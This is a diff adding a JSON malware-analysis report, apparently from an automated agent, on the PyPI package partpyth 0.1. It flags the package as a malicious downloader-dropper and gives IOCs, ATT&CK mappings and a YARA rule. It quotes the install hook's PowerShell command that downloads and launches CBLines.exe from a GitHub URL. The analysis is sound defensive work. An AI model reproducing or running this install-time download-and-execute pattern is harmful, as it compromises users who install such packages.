@@ -1,0 +1,162 @@
+{
+  "package": {
+    "name": "partpyth",
+    "version": "0.1",
+    "sha256": "6803cf9cb510ac493d6fd75d5d2f9502984d74961189c240e4618041ac4bd22c",
+    "files_count": 9
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "realtek_dropper",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-10-14-partpyth-v0.1",
+      "giống mẫu 2024-10-10-haaahhaha-v0.1",
+      "giống mẫu 2024-10-10-larpexodus-v0.1"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Tải và mở file từ URL cố định lạ",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 12,
+        "snippet": "download_command = f\"powershell -Command \\\"Invoke-WebRequest -Uri 'https://github.com/holdthatcode/e/raw/main/CBLines.exe' -OutFile '{output_file}'\\\"\""
+      },
+      "evidence_ids": [
+        "E12",
+        "E13"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://github.com/holdthatcode/e/raw/main/CBLines.exe",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 12
+      }
+    },
+    {
+      "type": "path",
+      "value": "CBLines.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstallCommand (dòng 6) chạy mã khi cài gói PyPI partpyth==0.1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:13",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại setup.py:13",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "evidence": "static_facts: rule T1059.001 tại setup.py:12",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_realtek_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"6803cf9cb510ac493d6fd75d5d2f9502984d74961189c240e4618041ac4bd22c\"\n        package = \"partpyth==0.1\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"https://github.com/holdthatcode/e/raw/main/CBLines.exe\" ascii wide nocase\n        $ioc0_b64 = \"https://github.com/holdthatcode/e/raw/main/CBLines.exe\" base64\n        $ioc1 = \"CBLines.exe\" ascii wide nocase\n        $ioc1_b64 = \"CBLines.exe\" base64\n        $near0 = \"download_command = f\\\"powershell -Command \\\\\\\"Invoke-WebRequest -Ur\" ascii\n        $near1 = \"download_result = subprocess.run(download_command, shell=True, t\" ascii\n        $near2 = \"output_file = os.path.join(os.getcwd(), \\\"CBLines.exe\\\")\" ascii\n        $near3 = \"if download_result.returncode == 0 and os.path.exists(output_fil\" ascii\n        $near4 = \"print(\\\"Download successful. Now opening the file...\\\")\" ascii\n        $near5 = \"\\\"\\\"\\\"Custom installation script.\\\"\\\"\\\"\" ascii\n        $near6 = \"open_command = f\\\"powershell -Command \\\\\\\"Start-Process '{output_fi\" ascii\n        $near7 = \"open_result = subprocess.run(open_command, shell=True, text=True\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 6 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 1.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7125,
+    "seconds": 13.52,
+    "ram_peak_mb": 398.5,
+    "ram_agent_peak_mb": 83.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 23,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.875,
+        "fpr": 0.0
+      },
+      "tpr": 1.0,
+      "fpr": 0.0,
+      "tpr_other": 1.0,
+      "other_total": 4,
+      "family_filter": "realtek_dropper",
+      "meets_target": true,
+      "ioc_only": {
+        "tpr": 1.0,
+        "fpr": 0.0,
+        "tpr_other": 1.0
+      },
+      "ms": 678
+    },
+    "package_subdir": "partpyth-0.1"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231148_inj-khong-guard/logs/20261230_231305_441749_inj03__orig.jsonl"
+}
